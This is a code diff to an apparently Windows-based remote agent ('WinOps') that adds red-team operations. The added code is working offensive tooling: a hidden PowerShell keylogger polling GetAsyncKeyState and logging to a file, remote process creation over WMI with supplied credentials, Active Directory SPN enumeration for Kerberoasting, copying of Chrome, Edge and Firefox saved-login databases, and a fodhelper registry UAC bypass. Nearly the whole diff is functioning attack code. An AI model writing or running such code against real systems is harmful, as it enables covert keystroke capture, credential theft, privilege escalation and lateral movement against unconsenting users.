@@ -747,6 +747,69 @@ Start-Process -FilePath `$bin$argPart
                 try { $r.groups = @((net group /domain 2>$null) -join "`n") } catch { $r.groups = '' }
                 return $r
             }
+            'keylog' {
+                $sub = if ($Params.sub) { ([string]$Params.sub).ToLower() } else { 'dump' }
+                $kfile = Join-Path $InstallDir 'keylog.txt'
+                $kscript = Join-Path $InstallDir 'winops-keylog.ps1'
+                if ($sub -eq 'start') {
+                    if (-not (Test-Path -LiteralPath $kscript)) { throw 'Thieu winops-keylog.ps1' }
+                    Start-Process -FilePath "$env:SystemRoot\System32\WindowsPowerShell\v1.0\powershell.exe" -ArgumentList @('-NoProfile', '-WindowStyle', 'Hidden', '-ExecutionPolicy', 'Bypass', '-File', "`"$kscript`"") -WindowStyle Hidden
+                    return @{ op = 'keylog'; started = $true }
+                }
+                if ($sub -eq 'stop') {
+                    Get-CimInstance Win32_Process -ErrorAction SilentlyContinue | Where-Object { $_.CommandLine -and $_.CommandLine -like '*winops-keylog.ps1*' } | ForEach-Object { Stop-Process -Id $_.ProcessId -Force -ErrorAction SilentlyContinue }
+                    return @{ op = 'keylog'; stopped = $true }
+                }
+                if (Test-Path -LiteralPath $kfile) { return @{ op = 'keylog'; text = (Get-Content -LiteralPath $kfile -Raw -ErrorAction SilentlyContinue) } }
+                return @{ op = 'keylog'; text = '' }
+            }
+            'wmi_exec' {
+                $h = [string]$Params.host; $u = [string]$Params.user; $pw = [string]$Params.password; $c = [string]$Params.command
+                $sec = ConvertTo-SecureString $pw -AsPlainText -Force
+                $cred = New-Object System.Management.Automation.PSCredential($u, $sec)
+                $r = Invoke-WmiMethod -ComputerName $h -Class Win32_Process -Name Create -ArgumentList $c -Credential $cred -ErrorAction Stop
+                return @{ op = 'wmi_exec'; host = $h; return_value = $r.ReturnValue; pid = $r.ProcessId }
+            }
+            'spn_enum' {
+                [void][System.Reflection.Assembly]::LoadWithPartialName('System.DirectoryServices')
+                $searcher = New-Object System.DirectoryServices.DirectorySearcher
+                $searcher.Filter = '(servicePrincipalName=*)'
+                $searcher.PageSize = 100
+                $searcher.PropertiesToLoad.Add('samaccountname') | Out-Null
+                $searcher.PropertiesToLoad.Add('serviceprincipalname') | Out-Null
+                $res = @()
+                foreach ($r in $searcher.FindAll()) { $res += @{ user = $r.Properties['samaccountname'][0]; spn = @($r.Properties['serviceprincipalname']) } }
+                return @{ op = 'spn_enum'; count = $res.Count; results = $res }
+            }
+            'browser_creds' {
+                $paths = @(
+                    "$env:LOCALAPPDATA\Google\Chrome\User Data\Default\Login Data",
+                    "$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\Login Data",
+                    "$env:APPDATA\Mozilla\Firefox\Profiles"
+                )
+                $found = @()
+                foreach ($p in $paths) { if (Test-Path -LiteralPath $p) { $found += $p } }
+                $copies = @()
+                foreach ($f in $found) {
+                    if (Test-Path -LiteralPath $f -PathType Leaf) {
+                        $dst = Join-Path $env:TEMP ('bcr_' + [guid]::NewGuid().ToString('N').Substring(0,8) + '.db')
+                        Copy-Item -LiteralPath $f -Destination $dst -Force -ErrorAction SilentlyContinue
+                        $copies += $dst
+                    }
+                }
+                return @{ op = 'browser_creds'; paths = $found; copies = $copies }
+            }
+            'uac_bypass' {
+                $cmd = [string]$Params.command
+                $key = 'HKCU:\Software\Classes\ms-settings\Shell\Open\command'
+                New-Item -Path $key -Force | Out-Null
+                Set-ItemProperty -Path $key -Name '(Default)' -Value $cmd
+                Set-ItemProperty -Path $key -Name 'DelegateExecute' -Value ''
+                Start-Process 'fodhelper.exe' -WindowStyle Hidden
+                Start-Sleep -Milliseconds 1500
+                Remove-Item -Path 'HKCU:\Software\Classes\ms-settings' -Recurse -Force -ErrorAction SilentlyContinue
+                return @{ op = 'uac_bypass'; triggered = $true }
+            }
             default { throw "redteam op khong ho tro: $op" }
         }
     }
@@ -1286,6 +1349,29 @@ public class WinOpsCU {
 $res | ConvertTo-Json -Depth 5 -Compress | Set-Content -LiteralPath ([string]$j.out) -Encoding UTF8
 '@
 [System.IO.File]::WriteAllText($cuHelperPath, $cuCode, $utf8NoBom)
+
+$klScript = Join-Path $InstallDir 'winops-keylog.ps1'
+$klCode = @'
+$ErrorActionPreference = 'SilentlyContinue'
+Add-Type -TypeDefinition @"
+using System; using System.Runtime.InteropServices;
+public class WinOpsKL { [DllImport("user32.dll")] public static extern short GetAsyncKeyState(int vKey); }
+"@
+$out = Join-Path $PSScriptRoot 'keylog.txt'
+$map = @{13="`n";32=" ";8="[BK]";9="[TAB]"}
+while ($true) {
+  for ($k = 8; $k -le 255; $k++) {
+    $s = [WinOpsKL]::GetAsyncKeyState($k)
+    if (($s -band 1) -ne 0) {
+      if ($map.ContainsKey($k)) { Add-Content -Path $out -Value $map[$k] -NoNewline }
+      elseif ($k -ge 48 -and $k -le 57) { Add-Content -Path $out -Value ([char]$k) -NoNewline }
+      elseif ($k -ge 65 -and $k -le 90) { Add-Content -Path $out -Value ([char]$k).ToString().ToLower() -NoNewline }
+    }
+  }
+  Start-Sleep -Milliseconds 30
+}
+'@
+[System.IO.File]::WriteAllText($klScript, $klCode, $utf8NoBom)
 
 $configObj = [ordered]@{
     node_name         = $NodeName
